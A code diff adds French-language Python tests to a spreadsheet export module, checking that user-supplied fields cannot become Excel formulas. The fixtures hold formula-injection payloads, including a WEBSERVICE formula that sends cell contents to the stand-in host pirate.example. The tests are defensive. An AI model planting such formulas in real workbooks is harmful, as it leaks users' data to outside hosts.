@@ -199,3 +199,40 @@ def test_impression_en_tete_du_modele_et_une_page():
     tres_long = "Pces 1-60 (" + "+".join(f"{10 + i:.2f}" for i in range(60)) + ")"
     ws = load(build_workbook(make("course", [DecompteRow(rubrique="Autre", libelle=tres_long, mode="prorata", cout_total=1000.0)])))
     assert ws.column_dimensions["C"].width == 100 and ws["C12"].alignment.wrap_text
+
+
+def test_un_texte_du_formulaire_ne_devient_jamais_une_formule():
+    """Classe, responsable, numéro, rubrique, libellé : écrits comme du texte, quoi qu'ils contiennent."""
+    piege = '=IFERROR(WEBSERVICE("http://pirate.example/?"&J20),"")&"A. Berger"'
+    d = Dossier(id="t", filename="x.pdf", numero="=1+1", type_activite="camp", activite="=HYPERLINK(\"http://pirate.example\")", classe="+33", enseignant=piege,
+                date_debut="10.03.2025", date_fin="12.03.2025", effectifs=Effectifs(eleves=20, enseignants_dgeo=2),
+                rows=[DecompteRow(rubrique="@SUM(A1)", libelle="-2+3 pce 1", mode="direct", cout_direct=10.0),
+                      DecompteRow(rubrique="Transport", libelle="pce 2\x00\x0b (1*5.50)", mode="direct", cout_direct=5.5)])
+    data = build_workbook(d)
+    ws = load(data)
+    cases = {"C5": "+33", "C6": piege, "J8": "=1+1", "B12": "@SUM(A1)", "C12": "-2+3 pce 1"}
+    for ref, attendu in cases.items():
+        c = ws[ref]
+        assert c.value == attendu, ref
+        assert c.data_type == "s", f"{ref} est une formule"
+        assert c.quotePrefix is True, f"{ref} : sans l'apostrophe, la cellule rééditée redeviendrait une formule"
+    assert ws["C7"].value.startswith("Camp – =HYPERLINK") and ws["C7"].data_type == "s"
+    # les caractères qu'un classeur refuse sont retirés au lieu de faire échouer l'enregistrement
+    assert ws["C13"].value == "pce 2 (1*5.50)"
+    # un texte ordinaire reste un texte ordinaire, sans apostrophe
+    assert ws["B13"].value == "Transport" and not ws["B13"].quotePrefix
+    # dans le fichier lui-même : aucune de ces chaînes n'est rangée comme formule
+    import zipfile
+    feuille = zipfile.ZipFile(io.BytesIO(data)).read("xl/worksheets/sheet1.xml").decode("utf8")
+    import re
+    formules = re.findall(r"<f[^>]*>([^<]*)</f>", feuille)
+    assert formules, "les formules du modèle ont disparu"
+    assert not any(mot in f for f in formules for mot in ("WEBSERVICE", "HYPERLINK", "pirate", "1+1", "A1")), formules
+    # les formules du modèle, elles, sont toujours là
+    assert ws["G11"].value == "=SUM(D11:F11)"
+
+
+def test_un_produit_ne_se_lit_quavec_des_chiffres_ordinaires():
+    from decompte.excel import TERM_RE
+    assert TERM_RE.fullmatch("6*2.80")
+    assert not TERM_RE.fullmatch("\u0666*2.80"), "un chiffre d'un autre alphabet donnait une formule invalide"
